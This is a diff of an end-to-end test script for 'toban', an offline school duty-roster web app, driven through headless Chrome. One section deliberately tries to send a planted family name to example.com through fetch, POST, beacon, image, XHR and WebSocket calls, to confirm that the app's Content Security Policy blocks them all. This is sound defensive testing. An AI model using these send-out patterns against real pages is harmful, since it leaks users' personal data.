@@ -1,64 +1,225 @@
-// ヘッドレス Chrome で site/index.html を実際に操作する確認（CDPを直接使う。依存なし）。使い方: node scripts/e2e.mjs
+// 配布 zip を展開して、file:// で toban.html をヘッドレス Chrome で実際に操作する確認（CDP直接・依存なし）。
+// 使い方: npm run release && node scripts/e2e.mjs
+//  - 日本語・空白を含む場所に展開して file:// で開く（Windows のユーザー名が日本語でも動くことの確認）
+//  - 外部への通信が1件も起きないこと（Network のログ ＋ CSP違反）を確かめる
+//  - 書き出し（xlsx・csv・iCal・zip・JSON）を本当にダウンロードして中身を検査する
 import { spawn } from 'node:child_process';
 import { setTimeout as sleep } from 'node:timers/promises';
-import path from 'node:path';
+import fs from 'node:fs'; import os from 'node:os'; import path from 'node:path'; import { createRequire } from 'node:module';
+const require = createRequire(import.meta.url);
+const T = require('../src/index.js');
+const root = path.resolve(path.dirname(new URL(import.meta.url).pathname), '..');
+const ver = require('../package.json').version;
 const chrome = process.env.CHROME || 'google-chrome';
-const file = 'file://' + path.resolve('site/index.html');
+
+// --- 配布 zip を展開（日本語・空白入りの場所）
+const work = fs.mkdtempSync(path.join(os.tmpdir(), 'toban-e2e-'));
+const base = path.join(work, 'とうばん 検証 フォルダ'); fs.mkdirSync(base);
+const zipPath = path.join(root, 'release', 'toban-v' + ver + '.zip');
+if (!fs.existsSync(zipPath)) { console.error('先に npm run release を実行してください'); process.exit(2); }
+const files = T.export.unzip(new Uint8Array(fs.readFileSync(zipPath)));
+for (const [name, text] of Object.entries(files)) { const p = path.join(base, name); fs.mkdirSync(path.dirname(p), { recursive: true }); fs.writeFileSync(p, text); }
+const html = path.join(base, 'toban-v' + ver, 'toban.html');
+const fileURL = new URL('file://' + encodeURI(html)).href;
+const dlDir = path.join(work, 'downloads'); fs.mkdirSync(dlDir);
+// 祝日CSVの試験用ファイル（内閣府の形式。2028年分は試験用に2027年の行の年を替えたもの＝実際の祝日ではない）
+const sjisFixture = path.join(root, 'tests', 'fixtures', 'syukujitsu-2024-2027.sjis.csv');
+const csv2028 = path.join(work, 'syukujitsu-2028-test.csv');
+const shifted = T.holidays.bundled().rows.filter((r) => r[0] >= '2026').map((r) => '2028/' + (+r[0].slice(5, 7)) + '/' + (+r[0].slice(8, 10)) + ',' + r[1]);
+fs.writeFileSync(csv2028, '国民の祝日・休日月日,国民の祝日・休日名称\n' + shifted.join('\n') + '\n');
+// 上の整形が崩れていないかを確かめておく
+const parsed2028 = T.holidays.parseCSV(fs.readFileSync(csv2028, 'utf8'));
+if (parsed2028.maxYear !== 2028) throw new Error('試験用CSVの作成に失敗');
+const jsonCsvFam = path.join(work, 'fam.csv');
+
 const port = 9333 + Math.floor(Math.random() * 500);
-const proc = spawn(chrome, ['--headless=new', '--no-sandbox', '--disable-gpu', '--remote-debugging-port=' + port, '--user-data-dir=/tmp/toban-e2e-' + port, 'about:blank'], { stdio: 'ignore' });
-let ws, id = 0; const pending = new Map(), errors = [];
+const proc = spawn(chrome, ['--headless=new', '--no-sandbox', '--disable-gpu', '--allow-file-access-from-files=false', '--remote-debugging-port=' + port, '--user-data-dir=' + path.join(work, 'profile'), 'about:blank'], { stdio: 'ignore' });
+let ws, id = 0; const pending = new Map(); const errors = [], requests = [], violations = [], failed = new Map(), responded = new Set();
+const isLocal = (u) => /^(file|blob|data):/.test(u);
+const external = () => requests.filter((r) => !isLocal(r.url));
+const checks = []; const ok = (name, cond, extra) => { checks.push([name, !!cond, extra]); };
 try {
   let target;
   for (let i = 0; i < 50 && !target; i++) { try { const r = await fetch('http://127.0.0.1:' + port + '/json/list'); target = (await r.json()).find((t) => t.type === 'page'); } catch (e) { await sleep(200); } }
   ws = new WebSocket(target.webSocketDebuggerUrl);
   await new Promise((r) => ws.addEventListener('open', r));
-  ws.addEventListener('message', (m) => { const d = JSON.parse(m.data); if (d.id && pending.has(d.id)) { pending.get(d.id)(d); pending.delete(d.id); } if (d.method === 'Runtime.exceptionThrown') errors.push(d.params.exceptionDetails.exception ? d.params.exceptionDetails.exception.description : d.params.exceptionDetails.text); });
+  ws.addEventListener('message', (m) => {
+    const d = JSON.parse(m.data);
+    if (d.id && pending.has(d.id)) { pending.get(d.id)(d); pending.delete(d.id); return; }
+    if (d.method === 'Runtime.exceptionThrown') errors.push(d.params.exceptionDetails.exception ? d.params.exceptionDetails.exception.description : d.params.exceptionDetails.text);
+    if (d.method === 'Network.requestWillBeSent') requests.push({ id: d.params.requestId, url: d.params.request.url, method: d.params.request.method, hasBody: !!d.params.request.postData });
+    if (d.method === 'Network.loadingFailed') failed.set(d.params.requestId, d.params.blockedReason || d.params.errorText);
+    if (d.method === 'Network.responseReceived') responded.add(d.params.requestId);
+    if (d.method === 'Log.entryAdded' && /Content Security Policy|violates/i.test(d.params.entry.text)) violations.push(d.params.entry.text);
+  });
   const send = (method, params) => new Promise((r) => { const i = ++id; pending.set(i, r); ws.send(JSON.stringify({ id: i, method, params })); });
-  const ev = async (expr) => { const r = await send('Runtime.evaluate', { expression: expr, awaitPromise: true, returnByValue: true }); if (r.result.exceptionDetails) throw new Error(expr + ' → ' + JSON.stringify(r.result.exceptionDetails)); return r.result.result.value; };
-  await send('Runtime.enable'); await send('Page.enable');
-  await send('Page.navigate', { url: file }); await sleep(800);
-  const checks = [];
-  const ok = (name, cond) => { checks.push([name, !!cond]); };
-  // ダウンロードとダイアログは記録だけする
-  await ev(`window.__dl=[]; URL.createObjectURL=(b)=>{window.__dl.push(b.size);return 'blob:x'}; window.confirm=()=>true; HTMLAnchorElement.prototype.click=function(){window.__dl.push(this.download)}; window.print=()=>{window.__printed=1}`);
-  const click = (sel) => ev(`(()=>{const e=document.querySelector(${JSON.stringify(sel)}); if(!e) throw new Error('no ${sel.replace(/'/g, '')}'); e.click(); return true})()`);
+  const ev = async (expr) => { const r = await send('Runtime.evaluate', { expression: expr, awaitPromise: true, returnByValue: true }); if (r.result.exceptionDetails) throw new Error(expr.slice(0, 120) + ' → ' + JSON.stringify(r.result.exceptionDetails).slice(0, 300)); return r.result.result.value; };
+  await send('Runtime.enable'); await send('Page.enable'); await send('Network.enable'); await send('Log.enable');
+  await send('Page.setDownloadBehavior', { behavior: 'allow', downloadPath: dlDir });
+  const open = async () => { await send('Page.navigate', { url: fileURL }); await sleep(900); await ev(`window.confirm=()=>true; window.print=()=>{window.__printed=(window.__printed||0)+1}; true`); };
+  const click = (sel) => ev(`(()=>{const e=document.querySelector(${JSON.stringify(sel)}); if(!e) throw new Error('no ' + ${JSON.stringify(sel)}); e.click(); return true})()`);
   const setVal = (sel, v) => ev(`(()=>{const e=document.querySelector(${JSON.stringify(sel)}); e.value=${JSON.stringify(v)}; e.dispatchEvent(new Event('change',{bubbles:true})); return true})()`);
-  // 外部通信が禁止されていること
-  ok('外部への fetch は CSP（connect-src）で止まる', (await ev(`new Promise((r)=>{document.addEventListener('securitypolicyviolation',(e)=>r(e.effectiveDirective),{once:true}); fetch('https://example.com/').catch(()=>{}); setTimeout(()=>r('no-violation'),2000)})`)) === 'connect-src');
-  // 新規作成 → 家庭を追加 → 当番を生成 → 作成
+  const text = (sel) => ev(`document.querySelector(${JSON.stringify(sel || 'main')}).textContent`);
+  const setFile = async (sel, file) => { const r = await send('Runtime.evaluate', { expression: `document.querySelector(${JSON.stringify(sel)})` }); await send('DOM.setFileInputFiles', { files: [file], objectId: r.result.result.objectId }); await sleep(400); };
+  const waitFile = async (pred, ms = 6000) => { for (let t = 0; t < ms; t += 150) { const f = fs.readdirSync(dlDir).filter((x) => !x.endsWith('.crdownload')).find(pred); if (f) { await sleep(100); return path.join(dlDir, f); } await sleep(150); } return null; };
+  const tab = async (t) => { await click('#tabs [data-tab=' + t + ']'); await sleep(80); };
+
+  // ===== 1. file:// で開く =====
+  await open();
+  ok('file:// で開ける（日本語・空白入りの場所）', (await ev('location.protocol')) === 'file:' && (await text('main')).includes('当番表を、公平に'));
+  ok('ネットワークなしで画面が出る（JS例外なし）', errors.length === 0, errors[0]);
+
+  // ===== 2. 個人情報が外に出ないこと =====
+  const MARK = 'ヒミツ家ゼロ';
   await click('[data-act=new]'); await sleep(100);
+  await click('[data-act=addfam]'); await setVal('[data-fi="0"] [data-fk=name]', MARK);
+  const attempts = await ev(`(async()=>{const r={}; const name=${JSON.stringify(MARK)};
+    r.fetch = await fetch('https://example.com/?n='+encodeURIComponent(name)).then(()=>'sent').catch(()=>'blocked');
+    r.fetchCao = await fetch('https://www8.cao.go.jp/chosei/shukujitsu/syukujitsu.csv').then(()=>'sent').catch(()=>'blocked');
+    r.post = await fetch('https://example.com/',{method:'POST',body:name}).then(()=>'sent').catch(()=>'blocked');
+    r.beacon = navigator.sendBeacon('https://example.com/', name) ? 'sent' : 'blocked';
+    r.img = await new Promise(res=>{const i=new Image(); i.onload=()=>res('sent'); i.onerror=()=>res('blocked'); i.src='https://example.com/p.png?n='+encodeURIComponent(name); setTimeout(()=>res('blocked'),1500)});
+    r.xhr = await new Promise(res=>{try{const x=new XMLHttpRequest(); x.open('GET','https://example.com/?n='+name); x.onload=()=>res('sent'); x.onerror=()=>res('blocked'); x.send()}catch(e){res('blocked')}});
+    r.ws = await new Promise(res=>{try{const w=new WebSocket('wss://example.com/'); w.onopen=()=>res('sent'); w.onerror=()=>res('blocked'); setTimeout(()=>res('blocked'),1500)}catch(e){res('blocked')}});
+    return r})()`);
+  await sleep(300);
+  ok('外部への送信（fetch / 内閣府へのfetch / POST / 画像 / XHR / WebSocket）は、ページ側から見てすべて失敗する', ['fetch', 'fetchCao', 'post', 'img', 'xhr', 'ws'].every((k) => attempts[k] === 'blocked'), JSON.stringify(attempts));
+  ok('Chrome が外部への要求を CSP で止めた（要求が出ても、すべて blockedReason=csp。応答を受け取ったものは0件）', external().length > 0 && external().every((r) => failed.get(r.id) === 'csp' && !responded.has(r.id)), JSON.stringify(external().map((r) => [r.method, r.url.slice(0, 40), failed.get(r.id)])));
+  ok('CSPが connect-src \'none\' と form-action \'none\' を宣言している', await ev(`(()=>{const c=document.querySelector('meta[http-equiv="Content-Security-Policy"]').content; return c.includes("connect-src 'none'") && c.includes("form-action 'none'") && c.includes("default-src 'none'")})()`));
+    ok('リンクを踏まずに、画面から外部へ自動で通信する処理がない（<a> は祝日CSVの手動リンクのみ）', await ev(`[...document.querySelectorAll('a[href]')].every(a=>a.href.startsWith('https://www8.cao.go.jp/')) || document.querySelectorAll('a[href]').length===0`));
+
+  // ===== 3. 新規作成 → 入力 → 祝日更新 → 日程 → ルール → 作成 =====
+  await tab('home'); await click('[data-act=new]');
   for (let i = 0; i < 6; i++) await click('[data-act=addfam]');
-  ok('家庭を6つ追加', await ev(`document.querySelectorAll('[data-fi]').length`) === 6);
+  await tab('families');
   await setVal('[data-fi="0"] [data-fk=name]', '佐藤'); await setVal('[data-fi="0"] [data-fk=children]', '1,3');
   await ev(`(()=>{const e=document.querySelector('[data-fi="1"] [data-fk=ngw][data-d="1"]'); e.checked=true; e.dispatchEvent(new Event('change',{bubbles:true}))})()`);
   await setVal('[data-fi="2"] [data-fk=exempt]', '乳幼児');
-  await click('#tabs [data-tab=duties]'); await sleep(50);
-  await setVal('#g-from', '2027-04-01'); await setVal('#g-to', '2027-05-31');
-  await click('[data-act=gen]'); await sleep(50);
-  const nd = await ev(`document.querySelector('main').textContent.match(/日程（(\\d+)件）/)[1]`);
-  ok('平日の日程を生成（祝日・除外日を除く）', +nd > 30 && +nd < 45);
-  await click('#tabs [data-tab=rules]'); await sleep(50);
+  for (let i = 3; i < 6; i++) await setVal(`[data-fi="${i}"] [data-fk=name]`, ['鈴木', '高橋', '田中'][i - 3]);
+  await tab('duties');
+  // 祝日: 同梱データ → 内閣府CSV(Shift_JIS)を取り込む → 2028年分を足す
+  ok('祝日データの出典と日付が表示される', /内閣府/.test(await text('#holcard')) && /取得日 \d{4}-\d{2}-\d{2}/.test(await text('#holcard')) && /2015〜2027年/.test(await text('#holcard')));
+  await setVal('#g-from', '2028-01-01'); await setVal('#g-to', '2028-01-31');
+  ok('2028年は祝日データなしと警告する', /2028年の祝日データがありません/.test(await text('#g-warn')));
+  await setFile('#f-hol', sjisFixture);
+  ok('Shift_JIS の内閣府CSVを取り込める', /取り込み日 \d{4}-\d{2}-\d{2}、2027年分まで/.test(await text('#holcard')));
+  ok('取り込んでも2028年はまだ警告', /2028年の祝日データがありません/.test(await text('#g-warn')));
+  await setFile('#f-hol', csv2028);
+  ok('2028年分を取り込むと警告が消え、表示が2028年まで進む', (await text('#g-warn')).trim() === '' && /2015〜2028年/.test(await text('#holcard')));
+  await ev(`document.querySelector('#g-ex').value=''`);
+  await click('[data-act=gen]'); await sleep(100);
+  const nd = +(await text('main')).match(/日程（(\d+)件）/)[1];
+  // 2028年1月の平日: 21日。祝日（試験用CSVでは 2028-01-01 / 01-11）を除く。1/1は土曜なので平日で除かれるのは 1/11（火）
+  const hol2028 = parsed2028.rows.map((r) => r[0]).filter((d) => d >= '2028-01-01' && d <= '2028-01-31');
+  const wdays = []; for (let d = 1; d <= 31; d++) { const iso = '2028-01-' + String(d).padStart(2, '0'); const w = new Date(iso + 'T00:00:00Z').getUTCDay(); if (w >= 1 && w <= 5 && !hol2028.includes(iso)) wdays.push(iso); }
+  ok('平日の日程を生成し、取り込んだ祝日を除く（件数が期待どおり）', nd === wdays.length, nd + ' vs ' + wdays.length);
+  // 日程を2027年の通常期間に作り直す
+  await click('[data-act=clearduties]'); await setVal('#g-from', '2027-04-01'); await setVal('#g-to', '2027-05-31'); await click('[data-act=gen]'); await sleep(100);
+  ok('2027年の日程（GW・祝日を除く）', +(await text('main')).match(/日程（(\d+)件）/)[1] > 30);
+  await tab('rules');
   await ev(`document.querySelector('#pasted').value = JSON.stringify({rules:[{id:'sato-no-mon',type:'avoid',who:{families:['佐藤さん']},duty:{weekdays:[1]},level:'hard',text:'佐藤さんは月曜NG'}]})`);
   await click('[data-act=checkrules]'); await sleep(50);
-  ok('Grokの答えを検査して通る', (await ev(`document.querySelector('#rulecheck').textContent`)).includes('1件とも検査に通りました'));
+  ok('Grok Bot の答え（JSON）を検査して通る', (await text('#rulecheck')).includes('1件とも検査に通りました'));
   await click('[data-act=addrules]'); await sleep(50);
   await ev(`document.querySelector('#pasted').value = JSON.stringify({rules:[{id:'x',type:'avoid',who:{families:['山田']},duty:{all:true},text:'山田さんは免除'}]})`);
   await click('[data-act=checkrules]'); await sleep(50);
-  ok('名簿にない家庭のルールは拒否', (await ev(`document.querySelector('#rulecheck').textContent`)).includes('名簿にありません'));
-  await click('#tabs [data-tab=result]'); await sleep(50);
-  await click('[data-act=solve]'); await sleep(3000);
-  ok('当番表ができる', (await ev(`document.querySelector('main').textContent`)).includes('なぜこの割り当てか'));
-  ok('佐藤さんは月曜に入っていない', await ev(`(()=>{const res=null; return [...document.querySelectorAll('tbody tr')].filter(tr=>tr.children[0].textContent.includes('(月)') && tr.textContent.includes('佐藤')).length===0})()`));
-  for (const a of ['xlsx', 'csv', 'famcsv', 'icszip', 'print']) await click('[data-act=' + a + ']');
-  await setVal('#viewfam', '0'); await sleep(50); await click('[data-act=ics]');
-  const dl = await ev('window.__dl');
-  ok('書き出し（xlsx・csv・家庭別csv・iCal zip・iCal）', dl.filter((x) => typeof x === 'string').length === 5 && (await ev('window.__printed')) === 1);
-  // デモ
-  await click('#tabs [data-tab=home]'); await sleep(50); await click('[data-act=demo]'); await sleep(100);
-  await click('[data-act=solve]'); await sleep(6000);
-  ok('デモで埋まらない枠なし', (await ev(`document.querySelectorAll('td .err').length`)) === 0);
-  ok('JS の例外なし', errors.length === 0);
-  checks.forEach(([n, c]) => console.log((c ? 'ok   ' : 'FAIL ') + n));
-  if (errors.length) console.log(errors);
+  ok('名簿にない家庭のルールは拒否', (await text('#rulecheck')).includes('名簿にありません'));
+  await tab('result'); await click('[data-act=solve]'); await sleep(3000);
+  ok('当番表ができる', (await text()).includes('なぜこの割り当てか'));
+  ok('佐藤さんは月曜に入っていない', await ev(`[...document.querySelectorAll('tbody tr')].filter(tr=>tr.children[0].textContent.includes('(月)') && tr.textContent.includes('佐藤')).length===0`));
+
+  // ===== 4. 手で1枠を差し替える（警告・数字の更新） =====
+  const snapshot = () => ev(`[...document.querySelectorAll('tbody tr')].map(tr=>tr.children[0].textContent+tr.children[tr.children.length-1].textContent).join('|')`);
+  const kpi = () => ev(`[...document.querySelectorAll('.kpi')].map(k=>k.textContent).join(' / ')`);
+  const before = await snapshot(), kpiBefore = await kpi();
+  // 佐藤さんが入っている枠をタップ
+  const slotSato = await ev(`(()=>{const b=[...document.querySelectorAll('button.chip')].find(b=>b.textContent==='佐藤'); b.click(); return +b.dataset.s})()`);
+  await sleep(150);
+  ok('名前をタップすると差し替えの画面が出る', await ev(`document.querySelector('#sheet').classList.contains('on') && !!document.querySelector('#ed-fam')`));
+  // 月曜の枠に、月曜NGの佐藤を入れようとする → 警告
+  const slotMon = await ev(`(()=>{const tr=[...document.querySelectorAll('tbody tr')].find(tr=>tr.children[0].textContent.includes('(月)') && !tr.textContent.includes('佐藤')); const b=tr.querySelector('button.chip'); return +b.dataset.s})()`);
+  await ev(`document.querySelector('[data-act=editclose]').click()`); await sleep(80);
+  await ev(`document.querySelector('button.chip[data-s="${slotMon}"]').click()`); await sleep(150);
+  const satoIdx = await ev(`[...document.querySelectorAll('#ed-fam option')].find(o=>o.textContent.startsWith('佐藤')).value`);
+  await setVal('#ed-fam', satoIdx); await sleep(80);
+  ok('必須の条件に反す差し替えは、選んだ時点で理由つきで警告する', /反します/.test(await text('#ed-info')) && /佐藤/.test(await text('#ed-info')));
+  let confirmMsg = '';
+  await ev(`window.confirm=(m)=>{window.__confirm=m; return true}`);
+  await click('[data-act=editapply]'); await sleep(200);
+  confirmMsg = await ev('window.__confirm');
+  ok('適用の前に確認が出て、適用すると違反が結果の上に表示され、数字が変わる', /必須の条件に反します/.test(confirmMsg) && /守れていない必須の条件/.test(await text('#viol')) && (await kpi()) !== kpiBefore);
+  // 元に戻す（違反のない候補に戻す）
+  const origName = await ev(`(()=>{const b=document.querySelector('button.chip[data-s="${slotMon}"]'); return b.textContent})()`);
+  await ev(`document.querySelector('button.chip[data-s="${slotMon}"]').click()`); await sleep(120);
+  const ok1 = await ev(`(()=>{const o=[...document.querySelectorAll('#ed-fam option')].find(o=>!o.textContent.includes('⚠') && !o.textContent.includes('いま') && !o.textContent.includes('免除') && o.value!=='-1'); return o.value})()`);
+  await setVal('#ed-fam', ok1); await sleep(60);
+  ok('違反のない候補を選ぶと「必須の条件はすべて守れます」', /すべて守れます/.test(await text('#ed-info')));
+  await ev(`window.confirm=()=>{window.__asked=1; return true}; window.__asked=0`);
+  await click('[data-act=editapply]'); await sleep(200);
+  ok('違反のない差し替えは確認なしで通り、違反の表示が消える', (await ev('window.__asked')) === 0 && !(await ev(`!!document.querySelector('#viol')`)) && /手直し 2 件/.test(await text()));
+  // 入れ替え
+  const s1 = await ev(`+document.querySelectorAll('button.chip')[3].dataset.s`);
+  await ev(`document.querySelectorAll('button.chip')[3].click()`); await sleep(100); await click('[data-act=editswap]'); await sleep(100);
+  ok('入れ替えモードの案内が出る', /入れ替える相手/.test(await text('#sheet')));
+  await ev(`document.querySelectorAll('button.chip')[9].click()`); await sleep(250);
+  ok('2枠の入れ替えができる（手直しの件数が増える）', /手直し [34] 件/.test(await text()));
+  const edited = await snapshot();
+  ok('手直しで当番表が変わった', edited !== before);
+
+  // ===== 5. 書き出し（本当にダウンロードして中身を検査） =====
+  for (const a of ['xlsx', 'csv', 'famcsv', 'icszip']) await click('[data-act=' + a + ']');
+  await click('[data-act=print]'); ok('印刷（window.print）が呼ばれる', (await ev('window.__printed')) === 1);
+  await ev(`document.querySelector('[data-act=icsfam][data-i="0"]').click()`);
+  await click('[data-act=savejson]');
+  const fx = await waitFile((f) => f.endsWith('.xlsx')), fc = await waitFile((f) => f === '当番表.csv'), ff = await waitFile((f) => f === '家庭別.csv'), fz = await waitFile((f) => f.endsWith('.zip')), fi = await waitFile((f) => f.endsWith('.ics') && f.includes('佐藤')), fj = await waitFile((f) => f.endsWith('.json'));
+  ok('ダウンロード: xlsx・csv・家庭別csv・iCal zip・家庭のiCal・JSON がPCに保存される', [fx, fc, ff, fz, fi, fj].every(Boolean), JSON.stringify(fs.readdirSync(dlDir)));
+  const x = T.export.unzip(new Uint8Array(fs.readFileSync(fx)));
+  ok('xlsx: 2シート、手直し後の担当が入っている', x['xl/workbook.xml'].includes('当番表') && x['xl/workbook.xml'].includes('家庭別と説明') && x['xl/worksheets/sheet1.xml'].includes('旗当番'));
+  const rowsCsv = T.export.parseCSV(fs.readFileSync(fc, 'utf8'));
+  ok('CSV: 日程の件数 + 見出し', rowsCsv.length === (await ev(`document.querySelectorAll('tbody tr').length`)) + 1 && rowsCsv[0][0] === '日付');
+  const ics = fs.readFileSync(fi, 'utf8');
+  const satoSlots = await ev(`[...document.querySelectorAll('tbody tr')].filter(tr=>[...tr.querySelectorAll('button.chip')].some(b=>b.textContent==='佐藤')).length`);
+  ok('家庭のiCal: 佐藤家の当番の数だけ予定があり、CRLF、Asia/Tokyo', ics.startsWith('BEGIN:VCALENDAR\r\n') && (ics.match(/BEGIN:VEVENT/g) || []).length === satoSlots && ics.includes('TZID=Asia/Tokyo') && !/[^\r]\n/.test(ics) && !ics.includes('山田'), (ics.match(/BEGIN:VEVENT/g) || []).length + ' vs ' + satoSlots);
+  ok('家庭のiCalには、ほかの家庭の名前が入っていない', !/鈴木|高橋|田中/.test(ics));
+  const z = T.export.unzip(new Uint8Array(fs.readFileSync(fz)));
+  ok('iCal zip: 当番のある家庭ごとに1ファイル', Object.keys(z).length >= 4 && Object.values(z).every((t) => t.startsWith('BEGIN:VCALENDAR')));
+  const saved = JSON.parse(fs.readFileSync(fj, 'utf8'));
+  ok('JSON保存: 名簿・当番・ルール・当番表（手直しを含む）が入っている', saved.families.length === 6 && saved.rules.length === 1 && saved.schedule && saved.schedule.manual >= 3);
+
+  // ===== 6. このPCに保存され、開き直しても残る =====
+  await open();
+  ok('開き直すと、保存されたデータが自動で開く', (await text()).includes('いま開いているもの') && (await ev(`localStorage.getItem('toban.project.v1')`)) !== null);
+  await tab('result'); await sleep(100);
+  ok('開き直した当番表が手直し後と同じ', (await snapshot()) === edited);
+  ok('手直しの件数も残る', /手直し [34] 件/.test(await text()));
+  await tab('families'); ok('家庭6件が残っている', (await text()).includes('家庭（6）'));
+
+  // ===== 7. JSON から読み込む（別のPCへの引っ越し） =====
+  await tab('home'); await click('[data-act=wipe]'); await sleep(100);
+  ok('全部消すと空に戻る', (await ev(`localStorage.getItem('toban.project.v1')`)) === null && (await text()).includes('当番表を、公平に'));
+  await open(); await tab('families'); ok('消したあと開き直すとデータなし', /まず|デモを開く/.test(await text()));
+  await setFile('#f-json', fj); await sleep(200);
+  await tab('result');
+  ok('JSONを読み込むと、同じ当番表（手直し込み）が戻る', (await snapshot()) === edited);
+
+  // ===== 8. 家庭CSVの読み込み =====
+  fs.writeFileSync(jsonCsvFam, T.export.familiesToCSV(saved.families));
+  await tab('families'); await setFile('#f-csv', jsonCsvFam); await sleep(200);
+  ok('家庭CSVを読み込める', (await text()).includes('家庭（6）'));
+
+  // ===== 9. デモ =====
+  await tab('home'); await click('[data-act=demo]'); await sleep(150); await click('[data-act=solve]'); await sleep(7000);
+  ok('デモ（60家庭）で埋まらない枠なし・違反なし', (await ev(`document.querySelectorAll('button.chip.unf').length`)) === 0 && !(await ev(`!!document.querySelector('#viol')`)));
+  ok('デモの公平さ（前年度込みの幅）が出る', /前年度込み負担の幅/.test(await text()));
+
+  // ===== 総括 =====
+  const extraExternal = external().filter((r) => !r.url.startsWith('https://example.com/'));
+  ok('最後まで、example.com への試験の要求以外に外部への要求は1件もない（全操作・全ダウンロードのあと）', extraExternal.length === 0 && external().every((r) => !responded.has(r.id)), JSON.stringify(extraExternal.map((r) => r.url.slice(0, 60))));
+  ok('JS の例外なし', errors.length === 0, errors[0]);
+  checks.forEach(([n, c, e]) => console.log((c ? 'ok   ' : 'FAIL ') + n + (c || !e ? '' : '  ← ' + e)));
+  console.log('\n' + checks.filter((c) => c[1]).length + '/' + checks.length + ' ok  （展開先: ' + html + '）');
   process.exitCode = checks.every((c) => c[1]) ? 0 : 1;
+} catch (e) {
+  checks.forEach(([n, c, x]) => console.log((c ? 'ok   ' : 'FAIL ') + n + (c || !x ? '' : '  ← ' + x)));
+  console.error('中断:', e.message); process.exitCode = 1;
 } finally { try { ws && ws.close(); } catch (e) { /* */ } proc.kill(); }
